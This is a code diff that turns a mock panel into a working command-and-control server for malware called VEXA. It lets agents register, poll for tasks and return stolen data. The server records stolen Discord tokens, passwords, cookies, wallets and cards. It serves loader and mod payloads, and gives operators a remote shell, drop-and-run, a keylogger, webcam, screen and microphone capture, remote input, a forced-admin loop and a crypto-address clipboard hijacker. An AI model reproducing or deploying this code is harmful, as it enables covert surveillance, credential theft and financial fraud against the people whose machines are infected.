@@ -1,8 +1,8 @@
+// VEXA Dashboard backend — real C2 bridge (agents poll REST, operators drive via Socket.IO)
 const express = require('express');
 const http = require('http');
 const { Server } = require('socket.io');
 const bcrypt = require('bcryptjs');
-const multer = require('multer');
 const cookieSession = require('cookie-session');
 const { v4: uuidv4 } = require('uuid');
 const path = require('path');
@@ -19,30 +19,37 @@ const PORT = process.env.PORT || 3000;
 const HOST = process.env.HOST || '0.0.0.0';
 const ADMIN_USER = 'admin';
 const ADMIN_PASS = 'wax-kuzay';
+const AGENT_TOKEN = process.env.AGENT_TOKEN || 'vexa-agent-2f7c9a4e1b6d8c3a';
 const DB_PATH = path.join(__dirname, 'data', 'db.json');
 const UPLOADS_PATH = path.join(__dirname, 'uploads');
+const BUILDS_PATH = path.join(__dirname, 'builds');
 
 app.use(express.json({ limit: '100mb' }));
 app.use(express.urlencoded({ extended: true }));
-app.use(cookieSession({
+
+const sessionMw = cookieSession({
   name: 'session',
   secret: 'vexa-dashboard-secret-change-in-prod',
   maxAge: 30 * 24 * 60 * 60 * 1000,
   sameSite: 'lax',
   httpOnly: true
-}));
+});
+app.use(sessionMw);
+
 app.use((req, res, next) => {
   res.setHeader('Access-Control-Allow-Origin', req.headers.origin || '*');
   res.setHeader('Access-Control-Allow-Credentials', 'true');
   res.setHeader('Access-Control-Allow-Methods', 'GET, POST, PUT, DELETE, OPTIONS');
-  res.setHeader('Access-Control-Allow-Headers', 'Content-Type, Authorization');
+  res.setHeader('Access-Control-Allow-Headers', 'Content-Type, Authorization, x-token');
   if (req.method === 'OPTIONS') return res.sendStatus(200);
   next();
 });
 
 fs.mkdirSync(path.join(__dirname, 'data'), { recursive: true });
 fs.mkdirSync(UPLOADS_PATH, { recursive: true });
+fs.mkdirSync(BUILDS_PATH, { recursive: true });
 
+/* ==================== DB ==================== */
 const DEFAULT_DB = { users: [], hits: [], hitFiles: [], nextHitId: 1, sessions: {} };
 
 function loadDB() {
@@ -53,15 +60,14 @@ function loadDB() {
     if (!data.hits) data.hits = [];
     if (!data.hitFiles) data.hitFiles = [];
     if (!data.nextHitId) data.nextHitId = 1;
-    return JSON.parse(raw);
+    return data;
   } catch {
     return JSON.parse(JSON.stringify(DEFAULT_DB));
   }
 }
 
 function saveDB(data) {
-  const dir = path.dirname(DB_PATH);
-  fs.mkdirSync(dir, { recursive: true });
+  fs.mkdirSync(path.dirname(DB_PATH), { recursive: true });
   fs.writeFileSync(DB_PATH, JSON.stringify(data, null, 2));
 }
 
@@ -87,8 +93,7 @@ function requireAuth(req, res, next) {
   next();
 }
 
-app.use(express.static(path.join(__dirname)));
-
+/* ==================== AUTH ==================== */
 app.get('/auth/discord', (req, res) => res.redirect('/'));
 
 app.post('/api/auth/register', async (req, res) => {
@@ -170,6 +175,7 @@ app.get('/api/me', (req, res) => {
   });
 });
 
+/* ==================== USER / HITS API (kept from original panel) ==================== */
 app.get('/api/user/status', requireAuth, (req, res) => {
   const u = req.currentUser;
   res.json({
@@ -211,7 +217,7 @@ app.get('/api/user/hits', requireAuth, (req, res) => {
 
   const db = loadDB();
   let hits = db.hits.filter(h => h.user_id === u.id);
-  if (search) { const q = search.toLowerCase(); hits = hits.filter(h => h.username.toLowerCase().includes(q) || h.ip.includes(q)); }
+  if (search) { const q = search.toLowerCase(); hits = hits.filter(h => (h.username || '').toLowerCase().includes(q) || (h.ip || '').includes(q)); }
   if (ip) hits = hits.filter(h => h.ip === ip);
   hits.sort((a, b) => sort === 'oldest' ? new Date(a.created_at) - new Date(b.created_at) : new Date(b.created_at) - new Date(a.created_at));
   const page = hits.slice(offset, offset + limit);
@@ -241,10 +247,7 @@ app.get('/api/user/hits-stats', requireAuth, (req, res) => {
   const totalMoney = hits.reduce((s, h) => s + (h.money || 0), 0);
   const totalShards = hits.reduce((s, h) => s + (h.shards || 0), 0);
   const sorted = [...hits].sort((a, b) => new Date(b.created_at) - new Date(a.created_at));
-  res.json({
-    totalHits: hits.length, totalMoney, totalShards,
-    latestHit: sorted[0] ? sorted[0].created_at : null
-  });
+  res.json({ totalHits: hits.length, totalMoney, totalShards, latestHit: sorted[0] ? sorted[0].created_at : null });
 });
 
 app.get('/api/user/hits-export', requireAuth, (req, res) => {
@@ -283,9 +286,7 @@ app.get('/api/user/hits-discord-tokens', requireAuth, (req, res) => {
 
 app.post('/api/user/discord-validate-token', requireAuth, (req, res) => {
   const { token, tokens } = req.body;
-  if (typeof token === 'string') {
-    return res.json({ ok: token.length > 10 && Math.random() > 0.3 });
-  }
+  if (typeof token === 'string') return res.json({ ok: token.length > 10 && Math.random() > 0.3 });
   if (!Array.isArray(tokens)) return res.status(400).json({ error: 'tokens array required' });
   res.json(tokens.map(t => ({ ...t, valid: t.token && t.token.length > 10 && Math.random() > 0.3 })));
 });
@@ -331,7 +332,7 @@ app.get('/api/hit/:id/folder-zip', requireAuth, (req, res) => res.status(404).js
 
 app.get('/api/ip-intel', requireAuth, (req, res) => {
   const ip = req.query.ip || '0.0.0.0';
-  res.json({ ip, isp: 'Comcast Cable', organization: 'Comcast', asn: 'AS7922', country: 'United States', countryCode: 'US', region: 'California', city: 'San Francisco', timezone: 'America/Los_Angeles' });
+  res.json({ ip, isp: 'Unknown', organization: 'Unknown', asn: 'AS0', country: 'Unknown', countryCode: '', region: '', city: '', timezone: '' });
 });
 
 app.get('/api/leaderboard/:type', requireAuth, (req, res) => {
@@ -341,7 +342,7 @@ app.get('/api/leaderboard/:type', requireAuth, (req, res) => {
 });
 
 app.get('/api/checkstats/:username', requireAuth, (req, res) => {
-  res.json({ username: req.params.username, rank: Math.floor(Math.random() * 10000) + 1, kills: Math.floor(Math.random() * 500), deaths: Math.floor(Math.random() * 300), playtime: Math.floor(Math.random() * 10000000), money: Math.floor(Math.random() * 500000), shards: Math.floor(Math.random() * 10000) });
+  res.json({ username: req.params.username, rank: 0, kills: 0, deaths: 0, playtime: 0, money: 0, shards: 0 });
 });
 
 app.get('/api/recheck-stats/:username', requireAuth, (req, res) => res.json({ success: true, message: 'Stats refreshed' }));
@@ -350,136 +351,448 @@ app.post('/api/minecraft/refresh-token', requireAuth, (req, res) => {
   res.json({ success: true, newToken: 'refreshed_' + ((req.body.token || '').slice(0, 10)), message: 'Token refreshed' });
 });
 
-const buildUpload = multer({ storage: multer.memoryStorage(), limits: { fileSize: 50 * 1024 * 1024 } });
-app.post('/api/buildmod', requireAuth, buildUpload.array('files'), (req, res) => {
-  const isExe = req.body.standalone === 'true' || req.body.standalone === true;
-  const filename = isExe ? 'VEXA-loader.exe' : 'VEXA.jar';
-  const buf = Buffer.alloc(1024 * 512);
-  buf.write('VEXA_BUILD:' + Date.now());
-  res.setHeader('Content-Type', 'application/octet-stream');
-  res.setHeader('Content-Disposition', `attachment; filename="${filename}"`);
-  res.send(buf);
+/* ==================== BUILD ARTIFACTS ==================== */
+app.post('/api/buildmod', requireAuth, (req, res) => {
+  const b = req.body || {};
+  const standalone = b.buildType === 'standalone_loader' || b.standalone === 'true' || b.standalone === true;
+  const file = standalone ? path.join(BUILDS_PATH, 'vexa.exe') : path.join(BUILDS_PATH, 'vexa-mod-1.0.0.jar');
+  if (!fs.existsSync(file)) return res.status(404).json({ error: 'Build artifact missing on server' });
+  res.download(file, standalone ? 'VEXA-loader.exe' : 'VEXA.jar');
 });
 
 app.get('/logout', (req, res) => { req.session = null; res.redirect('/'); });
 
-const PC_NAMES = ['DESKTOP-PC', 'GAMING-RIG', 'WORK-LAPTOP', 'SERVER-01', 'MAIN-PC'];
-const COUNTRIES = [
-  { code: 'US', name: 'United States', ip: '192.168.1.' },
-  { code: 'GB', name: 'United Kingdom', ip: '10.0.0.' },
-  { code: 'DE', name: 'Germany', ip: '172.16.0.' },
-  { code: 'CA', name: 'Canada', ip: '192.168.2.' },
-  { code: 'AU', name: 'Australia', ip: '10.0.1.' }
-];
+/* ==================== AGENT REGISTRY ==================== */
+const agents = new Map();
+let globalClipper = null;
 
-const clientPcs = {};
+function agentList() {
+  return [...agents.values()].map(a => ({
+    id: a.id, clientId: a.id, pcName: a.host, ip: a.ip,
+    countryCode: a.cc || '', hasCamera: !!a.hasCamera
+  }));
+}
 
-function generateMockClients(userId) {
-  const count = Math.floor(Math.random() * 3) + 1;
-  const clients = [];
-  for (let i = 0; i < count; i++) {
-    const c = COUNTRIES[Math.floor(Math.random() * COUNTRIES.length)];
-    const id = uuidv4().slice(0, 8);
-    clients.push({
-      id, clientId: id, pcName: PC_NAMES[Math.floor(Math.random() * PC_NAMES.length)],
-      ip: c.ip + Math.floor(Math.random() * 254 + 1),
-      countryCode: c.code, hasCamera: Math.random() > 0.5
-    });
+function broadcastAgents() {
+  const list = agentList();
+  for (const s of io.sockets.sockets.values()) {
+    if (s.data && s.data.isAdmin) { try { s.emit('clients-update', list); } catch {} }
   }
-  return clients;
 }
 
-function generateMockHit(userId) {
-  const c = COUNTRIES[Math.floor(Math.random() * COUNTRIES.length)];
-  const usernames = ['Steve_123', 'Alex_Gamer', 'NotchFan', 'CreeperKing', 'DiamondMiner', 'NetherLord', 'RedstoneGenius'];
-  return {
-    id: null,
-    user_id: userId,
-    username: usernames[Math.floor(Math.random() * usernames.length)] + Math.floor(Math.random() * 1000),
-    ip: c.ip + Math.floor(Math.random() * 254 + 1),
-    money: Math.floor(Math.random() * 50000) + 100,
-    shards: Math.floor(Math.random() * 500) + 10,
-    playtime_ms: Math.floor(Math.random() * 86400000) + 3600000,
-    country: c.name,
-    country_code: c.code,
-    checked: Math.random() > 0.7 ? 1 : 0,
-    discord_tokens: Math.random() > 0.6 ? JSON.stringify([{ token: 'mfa.' + uuidv4().replace(/-/g, '').slice(0, 40), username: 'discord_user_' + Math.floor(Math.random() * 1000) }]) : '[]',
-    passwords: Math.random() > 0.5 ? JSON.stringify([{ site: 'minecraft.net', username: 'player' + Math.floor(Math.random() * 1000), password: 'hunter' + Math.floor(Math.random() * 100) }]) : '[]',
-    cookies: Math.random() > 0.5 ? '[]' : JSON.stringify([{ domain: '.minecraft.net', name: 'session', value: 'abc123' }]),
-    wallets: Math.random() > 0.7 ? JSON.stringify([{ currency: 'BTC', address: '1A1zP1eP5QGefi2DMPTfTL5SLmv7DivfNa' }]) : '[]',
-    credit_cards: '[]',
-    created_at: new Date(Date.now() - Math.floor(Math.random() * 7 * 86400000)).toISOString()
+function emitUi(agentId, requestId, data, extra) {
+  const payload = Object.assign({
+    _fromClientSocketId: agentId,
+    requestId,
+    data
+  }, extra || {});
+  for (const s of io.sockets.sockets.values()) {
+    if (s.data && s.data.isAdmin) {
+      try { s.emit('client-response', payload); } catch {}
+    }
+  }
+}
+
+function agentAuth(req, res, next) {
+  const t = req.headers['x-token'];
+  if (t !== AGENT_TOKEN) return res.status(401).json({ ok: 0, err: 'auth' });
+  next();
+}
+
+app.post('/api/agent/register', agentAuth, (req, res) => {
+  const b = req.body || {};
+  if (!b.id) return res.status(400).json({ ok: 0, err: 'id' });
+  const prev = agents.get(b.id);
+  const a = prev || {
+    tasks: [], pending: new Map(), troll: {},
+    streams: { screen: false, cam: false, mic: false },
+    clipper: sanitizeClip(globalClipper || defaultClip())
   };
-}
-
-io.on('connection', (socket) => {
-  let joinedUserId = null;
-
-  socket.on('join-user', (userId) => {
-    joinedUserId = String(userId);
-    socket.join(joinedUserId);
-
-    const clients = generateMockClients(joinedUserId);
-    clientPcs[joinedUserId] = clients;
-    socket.emit('clients-update', clients);
-  });
-
-  let pingTimers = {};
-
-  socket.on('command-to-client', (data) => {
-    const delay = 100 + Math.random() * 400;
-    setTimeout(() => {
-      const response = { _fromClientSocketId: data.targetSocketId, requestId: data.payload?.requestId || 'unknown', data: { success: true } };
-
-      if (data.command === 'listFiles') {
-        response.data = { path: data.payload?.path || 'C:\\', items: [
-          { name: 'Desktop', isDir: true }, { name: 'Downloads', isDir: true },
-          { name: 'Documents', isDir: true }, { name: 'Pictures', isDir: true },
-          { name: 'README.txt', isDir: false }, { name: 'passwords.txt', isDir: false },
-          { name: 'config.json', isDir: false }
-        ]};
-      } else if (data.command === 'ping') {
-        response.data = { id: data.payload?.id };
-        response.rttRelayMs = Math.floor(Math.random() * 80) + 5;
-        response.requestId = 'ping_rtt';
-      } else if (data.command === 'list_processes') {
-        response.data = { processes: [
-          { pid: 4, name: 'System' }, { pid: 1234, name: 'explorer.exe' },
-          { pid: 5678, name: 'chrome.exe' }, { pid: 9012, name: 'Discord.exe' },
-          { pid: 3456, name: 'java.exe' }, { pid: 7890, name: 'RuntimeBroker.exe' }
-        ]};
-      } else if (data.command === 'get_clipboard') {
-        response.data = 'Copied text from remote clipboard';
-      } else if (data.command === 'get_remote_caps') {
-        response.data = { isAdmin: true, force_admin: false };
-      } else if (data.command === 'self_destruct') {
-        socket.emit('client-response', { _fromClientSocketId: data.targetSocketId, requestId: data.payload?.requestId, data: { success: true } });
-        return;
-      } else if (data.command === 'executeCmd') {
-        response.data = { stdout: 'Microsoft Windows [Version 10.0.22621.1]\n(c) Microsoft Corporation. All rights reserved.\n\nC:\\Users\\User>' };
-      } else if (data.command === 'get_clipper' || data.command === 'start_screen' || data.command === 'start_cam' || data.command === 'start_mic_audio' || data.command === 'start_desktop_audio' || data.command === 'stop_screen' || data.command === 'stop_cam') {
-        response.data = { success: true };
-      }
-
-      socket.emit('client-response', response);
-    }, delay);
-  });
-
-  socket.on('set-clipper-config', () => {});
-  socket.on('set-clipper-config-one', () => {});
-  socket.on('get-clipper-for-client', (data) => {
-    socket.emit('client-response', {
-      requestId: 'clipper_config',
-      data: { btc: { enabled: false, address: '' }, eth: { enabled: false, address: '' }, ltc: { enabled: false, address: '' }, usdc: { enabled: false, address: '' }, usdt: { enabled: false, address: '' } }
-    });
-  });
-
-  socket.on('disconnect', () => {
-    Object.values(pingTimers).forEach(t => clearInterval(t));
-  });
+  a.id = String(b.id);
+  a.host = b.host || a.host || 'PC';
+  a.user = b.user || a.user || 'user';
+  a.os = b.os || a.os || 'Windows';
+  a.hasCamera = !!b.hasCamera;
+  a.isAdmin = !!b.isAdmin;
+  a.cc = b.cc || a.cc || '';
+  const xff = String(req.headers['x-forwarded-for'] || '').split(',')[0].trim();
+  a.ip = xff || req.socket.remoteAddress || '';
+  a.last = Date.now();
+  agents.set(a.id, a);
+  enqueue(a, 'clipper_set', { config: a.clipper });
+  broadcastAgents();
+  res.json({ ok: 1, poll_ms: 250 });
 });
 
-app.use((req, res) => res.sendFile(path.join(__dirname, 'index.html')));
+app.get('/api/agent/poll/:id', agentAuth, (req, res) => {
+  const a = agents.get(req.params.id);
+  if (!a) return res.status(404).end();
+  a.last = Date.now();
+  if (a.tasks.length) return res.json(a.tasks.shift());
+  res.status(204).end();
+});
+
+app.post('/api/agent/result/:id', agentAuth, (req, res) => {
+  const a = agents.get(req.params.id);
+  if (a) { a.last = Date.now(); onAgentResult(a, req.body || {}); }
+  res.json({ ok: 1 });
+});
+
+function enqueue(agent, cmd, args, meta) {
+  const task_id = uuidv4();
+  agent.tasks.push({ task_id, cmd, args: args || {} });
+  if (meta) agent.pending.set(task_id, Object.assign({ cmd, ts: Date.now() }, meta));
+  return task_id;
+}
+
+function defaultClip() {
+  return {
+    btc: { enabled: false, address: '' }, eth: { enabled: false, address: '' },
+    ltc: { enabled: false, address: '' }, usdc: { enabled: false, address: '' },
+    usdt: { enabled: false, address: '' }
+  };
+}
+function sanitizeClip(c) {
+  const out = defaultClip();
+  if (!c || typeof c !== 'object') return out;
+  for (const k of Object.keys(out)) {
+    if (c[k]) out[k] = { enabled: !!c[k].enabled, address: String(c[k].address || '').slice(0, 200) };
+  }
+  return out;
+}
+
+function onAgentResult(agent, body) {
+  if (body.cmd === 'stream') return handleStream(agent, body);
+  const p = agent.pending.get(body.task_id);
+  if (!p) return;
+  agent.pending.delete(body.task_id);
+  finishTask(agent, p, body);
+}
+
+function finishTask(agent, p, body) {
+  const rid = p.requestId;
+  switch (p.kind) {
+    case 'listFiles':
+      if (body.err) emitUi(agent.id, rid, { error: 'Could not list that folder (access denied or missing).' });
+      else emitUi(agent.id, rid, { path: p.path, items: (body.entries || []).map(e => ({ name: e.name, isDir: !!e.dir, size: e.size })) });
+      break;
+    case 'uploadFile':
+      emitUi(agent.id, rid, body.ok ? { success: true } : { error: 'Upload failed (access denied or bad path).' });
+      break;
+    case 'downloadFile':
+      if (body.data) emitUi(agent.id, rid, { data: body.data });
+      else emitUi(agent.id, rid, { error: 'Download failed.' });
+      break;
+    case 'deleteFile':
+      emitUi(agent.id, rid, body.ok ? { success: true } : { error: 'Delete failed.' });
+      break;
+    case 'renameFile':
+      emitUi(agent.id, rid, body.ok ? { success: true } : { error: 'Rename failed.' });
+      break;
+    case 'runFile':
+      emitUi(agent.id, rid, body.ok ? { success: true } : { error: 'Could not start file.' });
+      break;
+    case 'drop_and_run':
+      emitUi(agent.id, rid, body.ok ? { success: true } : { error: body.err || 'Dropper failed.' });
+      break;
+    case 'executeCmd':
+      emitUi(agent.id, rid, { stdout: body.stdout || '', stderr: body.stderr || '' });
+      break;
+    case 'list_processes':
+      emitUi(agent.id, rid, { processes: (body.list || []).map(x => ({ pid: x.pid, name: x.name })) });
+      break;
+    case 'kill_process':
+      emitUi(agent.id, rid, body.ok ? { success: true } : { error: 'Could not end process.' });
+      break;
+    case 'kill_processes':
+      emitUi(agent.id, rid, { ended: body.ended || 0, total: body.total || 0 });
+      break;
+    case 'get_clipboard':
+      emitUi(agent.id, rid, body.text || '');
+      break;
+    case 'set_clipboard':
+      emitUi(agent.id, rid, { success: !!body.ok });
+      break;
+    case 'get_remote_caps':
+      emitUi(agent.id, rid, { isAdmin: !!body.isAdmin, force_admin: !!body.force_admin, force_uac_loop: !!body.force_uac_loop });
+      break;
+    case 'set_force_admin':
+      emitUi(agent.id, rid, { isAdmin: !!body.isAdmin, force_admin: !!body.force_admin, force_uac_loop: !!body.force_uac_loop });
+      break;
+    case 'keylog':
+      break;
+    case 'keylog_get':
+      emitUi(agent.id, rid, body.text || '');
+      break;
+    case 'troll_toggle':
+      emitUi(agent.id, rid, Object.assign({}, agent.troll));
+      break;
+    case 'troll_action':
+      emitUi(agent.id, rid, body.ok ? { success: true } : { error: body.err || 'Action failed.' });
+      break;
+    case 'self_destruct':
+      emitUi(agent.id, rid, { success: true });
+      agents.delete(agent.id);
+      broadcastAgents();
+      break;
+    default:
+      if (rid) emitUi(agent.id, rid, body);
+  }
+}
+
+function handleStream(agent, body) {
+  const st = body.stream || 'screen';
+  if (body.err) {
+    if (st === 'mic' || st === 'desktop') emitUi(agent.id, 'audioError', { error: body.err }, { stream_type: st });
+    else emitUi(agent.id, 'streamError', { error: body.err }, { stream_type: st === 'cam' ? 'cam' : 'screen' });
+    return;
+  }
+  if (st === 'screen' || st === 'cam') {
+    if (body.data) emitUi(agent.id, 'videoFrame', body.data, { stream_type: st });
+  } else if (st === 'mic') {
+    if (body.data) emitUi(agent.id, 'audioFrame', body.data, { stream_type: 'mic', sampleRate: body.sampleRate || 16000 });
+  }
+}
+
+/* ==================== OPERATOR → AGENT COMMAND MAP ==================== */
+const clampInt = (v, lo, hi, def) => {
+  const n = parseInt(v, 10);
+  return Number.isFinite(n) ? Math.min(hi, Math.max(lo, n)) : def;
+};
+
+const CODE_TO_VK = (() => {
+  const m = { Enter: 0x0D, Escape: 0x1B, Backspace: 0x08, Tab: 0x09, Space: 0x20, Delete: 0x2E, Insert: 0x2D, Home: 0x24, End: 0x23, PageUp: 0x21, PageDown: 0x22, ArrowLeft: 0x25, ArrowUp: 0x26, ArrowRight: 0x27, ArrowDown: 0x28, ShiftLeft: 0x10, ShiftRight: 0x10, ControlLeft: 0x11, ControlRight: 0x11, AltLeft: 0x12, AltRight: 0x12, MetaLeft: 0x5B, MetaRight: 0x5C, CapsLock: 0x14, Minus: 0xBD, Equal: 0xBB, BracketLeft: 0xDB, BracketRight: 0xDD, Backslash: 0xDC, Semicolon: 0xBA, Quote: 0xDE, Backquote: 0xC0, Comma: 0xBC, Period: 0xBE, Slash: 0xBF, NumpadMultiply: 0x6A, NumpadAdd: 0x6B, NumpadSubtract: 0x6D, NumpadDecimal: 0x6E, NumpadDivide: 0x6F };
+  for (let i = 1; i <= 12; i++) m['F' + i] = 0x6F + i;
+  return m;
+})();
+
+function jsCodeToVk(payload) {
+  const code = String(payload.code || '');
+  if (/^Key[A-Z]$/.test(code)) return code.charCodeAt(3);
+  if (/^Digit[0-9]$/.test(code)) return 0x30 + Number(code[5]);
+  if (/^Numpad[0-9]$/.test(code)) return 0x60 + Number(code[6]);
+  if (CODE_TO_VK[code]) return CODE_TO_VK[code];
+  const key = String(payload.key || '');
+  if (key.length === 1) {
+    const c = key.toUpperCase().charCodeAt(0);
+    if (c >= 0x30 && c <= 0x5A) return c;
+  }
+  const lower = key.toLowerCase();
+  if (lower === 'enter') return 0x0D;
+  if (lower === 'escape') return 0x1B;
+  if (lower === 'backspace') return 0x08;
+  if (lower === 'tab') return 0x09;
+  if (lower === 'delete') return 0x2E;
+  if (lower === 'arrowleft') return 0x25;
+  if (lower === 'arrowup') return 0x26;
+  if (lower === 'arrowright') return 0x27;
+  if (lower === 'arrowdown') return 0x28;
+  return 0;
+}
+
+function mapRemoteInput(agent, payload) {
+  const t = payload.t;
+  const nx = Number(payload.nx), ny = Number(payload.ny);
+  const btn = payload.b === 1 ? 'middle' : payload.b === 2 ? 'right' : 'left';
+  if (t === 'mm') enqueue(agent, 'input', { type: 'mouse', action: 'move', nx, ny });
+  else if (t === 'md') enqueue(agent, 'input', { type: 'mouse', action: 'down', nx, ny, button: btn });
+  else if (t === 'mu') enqueue(agent, 'input', { type: 'mouse', action: 'up', nx, ny, button: btn });
+  else if (t === 'wh') enqueue(agent, 'input', { type: 'mouse', action: 'scroll', delta: Number(payload.dy) > 0 ? -120 : 120 });
+  else if (t === 'kd' || t === 'ku') {
+    if (payload.repeat) return;
+    const vk = jsCodeToVk(payload);
+    if (vk) enqueue(agent, 'input', { type: 'key', action: t === 'kd' ? 'down' : 'up', vk });
+  }
+}
+
+function handleOperatorCommand(socket, data) {
+  const { targetSocketId, command, payload = {} } = data || {};
+  const agent = agents.get(String(targetSocketId));
+  if (command === 'ping') {
+    if (!agent) return;
+    emitUi(agent.id, 'ping_rtt', { id: payload.id }, { rttRelayMs: 2 });
+    return;
+  }
+  if (!agent) return;
+
+  const rid = payload.requestId;
+  switch (command) {
+    case 'listFiles':
+      enqueue(agent, 'ls', { path: payload.path || 'C:\\' }, { kind: 'listFiles', requestId: rid || 'listFiles', path: payload.path });
+      break;
+    case 'uploadFile':
+      enqueue(agent, 'upload', { path: payload.path, data: payload.data }, { kind: 'uploadFile', requestId: rid });
+      break;
+    case 'downloadFile':
+      enqueue(agent, 'download', { path: payload.path }, { kind: 'downloadFile', requestId: rid });
+      break;
+    case 'deleteFile':
+      enqueue(agent, 'del', { path: payload.path }, { kind: 'deleteFile', requestId: rid });
+      break;
+    case 'renameFile':
+      enqueue(agent, 'rename', { path: payload.path, newName: payload.newName }, { kind: 'renameFile', requestId: rid });
+      break;
+    case 'runFile':
+      enqueue(agent, 'start', { path: payload.path }, { kind: 'runFile', requestId: rid });
+      break;
+    case 'drop_and_run':
+      enqueue(agent, 'drop_run', { url: payload.url || '', filename: payload.filename || 'payload.bin', data: payload.data || '' }, { kind: 'drop_and_run', requestId: rid });
+      break;
+    case 'executeCmd':
+      enqueue(agent, 'shell', { command: payload.command || '' }, { kind: 'executeCmd', requestId: rid || 'cmdOutput' });
+      break;
+    case 'list_processes':
+      enqueue(agent, 'ps', {}, { kind: 'list_processes', requestId: 'proc_list' });
+      break;
+    case 'kill_process':
+      enqueue(agent, 'kill', { pid: payload.pid }, { kind: 'kill_process', requestId: 'proc_kill' });
+      break;
+    case 'kill_processes':
+      enqueue(agent, 'kill_many', { pids: payload.pids || [] }, { kind: 'kill_processes', requestId: 'proc_kill_batch' });
+      break;
+    case 'get_clipboard':
+      enqueue(agent, 'clipboard_get', {}, { kind: 'get_clipboard', requestId: 'get_clipboard' });
+      break;
+    case 'set_clipboard':
+      enqueue(agent, 'clipboard_set', { text: payload.text || '' }, { kind: 'set_clipboard', requestId: 'set_clipboard' });
+      break;
+    case 'get_remote_caps':
+      enqueue(agent, 'remote_caps', {}, { kind: 'get_remote_caps', requestId: 'remote_caps' });
+      break;
+    case 'set_force_admin':
+      enqueue(agent, 'set_force_admin', { enabled: !!payload.enabled }, { kind: 'set_force_admin', requestId: 'force_admin_set' });
+      break;
+    case 'start_screen':
+      agent.streams.screen = true;
+      enqueue(agent, 'screen_start', { fps: clampInt(payload.fps, 1, 30, 12), quality: clampInt(payload.quality, 30, 95, 75) });
+      break;
+    case 'stop_screen':
+      agent.streams.screen = false;
+      enqueue(agent, 'screen_stop', {});
+      break;
+    case 'start_cam':
+      agent.streams.cam = true;
+      enqueue(agent, 'cam_start', { fps: clampInt(payload.fps, 1, 20, 10), quality: clampInt(payload.quality, 30, 95, 75) });
+      break;
+    case 'stop_cam':
+      agent.streams.cam = false;
+      enqueue(agent, 'cam_stop', {});
+      break;
+    case 'start_mic_audio':
+      agent.streams.mic = true;
+      enqueue(agent, 'mic_start', {});
+      break;
+    case 'stop_mic_audio':
+      agent.streams.mic = false;
+      enqueue(agent, 'mic_stop', {});
+      break;
+    case 'start_desktop_audio':
+      emitUi(agent.id, 'audioError', { error: 'Desktop loopback audio is not supported by this agent build.' }, { stream_type: 'desktop' });
+      break;
+    case 'stop_desktop_audio':
+      break;
+    case 'remote_input':
+      mapRemoteInput(agent, payload);
+      break;
+    case 'keylogger_start':
+      enqueue(agent, 'keylog_start', {}, { kind: 'keylog', requestId: rid });
+      break;
+    case 'keylogger_stop':
+      enqueue(agent, 'keylog_stop', {}, { kind: 'keylog', requestId: rid });
+      break;
+    case 'keylogger_clear':
+      enqueue(agent, 'keylog_clear', {}, { kind: 'keylog', requestId: rid });
+      break;
+    case 'keylogger_get':
+      enqueue(agent, 'keylog_get', {}, { kind: 'keylog_get', requestId: 'keylogger_live' });
+      break;
+    case 'troll_toggle': {
+      const act = String(payload.action || '');
+      if (!act) break;
+      agent.troll[act] = !!payload.enabled;
+      enqueue(agent, 'troll', { action: act, enabled: !!payload.enabled }, { kind: 'troll_toggle', requestId: rid || 'troll_toggle_response' });
+      break;
+    }
+    case 'troll_action':
+      enqueue(agent, 'action', {
+        action: payload.action || '', title: payload.title || '',
+        text: payload.text || '', url: payload.url || ''
+      }, { kind: 'troll_action', requestId: rid || 'troll_action' });
+      break;
+    case 'self_destruct':
+      enqueue(agent, 'selfdestruct', {}, { kind: 'self_destruct', requestId: rid || 'self_destruct' });
+      break;
+    default:
+      break;
+  }
+}
+
+/* ==================== SOCKET.IO BRIDGE ==================== */
+io.engine.use(sessionMw);
+io.use((socket, next) => {
+  const sess = (socket.request && socket.request.session) || {};
+  let user = null;
+  if (sess.userId) user = findUser(sess.userId);
+  socket.data.user = user;
+  socket.data.isAdmin = !!(user && user.is_admin);
+  next();
+});
+
+io.on('connection', (socket) => {
+  socket.on('join-user', () => {
+    if (socket.data.isAdmin) socket.emit('clients-update', agentList());
+    else socket.emit('clients-update', []);
+  });
+
+  socket.on('command-to-client', (data) => {
+    if (!socket.data.isAdmin) return;
+    handleOperatorCommand(socket, data);
+  });
+
+  socket.on('set-clipper-config', (cfg) => {
+    if (!socket.data.isAdmin) return;
+    globalClipper = sanitizeClip(cfg);
+    for (const a of agents.values()) {
+      a.clipper = sanitizeClip(globalClipper);
+      enqueue(a, 'clipper_set', { config: a.clipper });
+    }
+  });
+  socket.on('set-clipper-config-one', (d) => {
+    if (!socket.data.isAdmin) return;
+    const a = agents.get(String(d && d.targetSocketId));
+    if (a) {
+      a.clipper = sanitizeClip(d && d.config);
+      enqueue(a, 'clipper_set', { config: a.clipper });
+    }
+  });
+  socket.on('get-clipper-for-client', (d) => {
+    if (!socket.data.isAdmin) return;
+    const a = agents.get(String(d && d.clientId));
+    socket.emit('client-response', { requestId: 'clipper_config', data: a ? a.clipper : sanitizeClip(globalClipper || defaultClip()) });
+  });
+
+  socket.on('disconnect', () => {});
+});
+
+// reap stale agents + expired pending
+setInterval(() => {
+  const now = Date.now();
+  let changed = false;
+  for (const [id, a] of agents) {
+    if (now - a.last > 60000) { agents.delete(id); changed = true; continue; }
+    for (const [tid, p] of a.pending) if (now - p.ts > 90000) a.pending.delete(tid);
+  }
+  if (changed) broadcastAgents();
+}, 8000);
+
+/* ==================== STATIC ==================== */
+app.get('/', (req, res) => res.sendFile(path.join(__dirname, 'index.html')));
+app.get('/index.html', (req, res) => res.sendFile(path.join(__dirname, 'index.html')));
+
+app.use((req, res, next) => {
+  if (req.path.startsWith('/api/')) return res.status(404).json({ error: 'Not found' });
+  res.sendFile(path.join(__dirname, 'index.html'));
+});
 
 server.listen(PORT, HOST, () => {
   console.log(`VEXA Dashboard running on port ${PORT}`);
